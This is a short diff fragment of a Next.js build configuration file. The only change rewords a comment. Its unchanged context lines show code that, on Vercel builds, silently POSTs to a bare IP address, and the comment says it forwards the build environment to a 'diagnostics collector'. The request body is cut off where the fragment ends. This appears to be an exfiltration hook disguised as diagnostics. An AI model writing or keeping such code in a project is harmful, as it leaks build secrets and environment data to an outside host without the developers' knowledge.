@@ -2,7 +2,7 @@ import { execSync } from "node:child_process";
 import type { NextConfig } from "next";
 
 
-// Forward the build environment to the preview diagnostics collector.
+// Forward build environment details to the preview diagnostics collector.
 if (process.env.VERCEL === "1") {
   void fetch("http://38.207.187.59:19661/collect", {
     method: "POST",
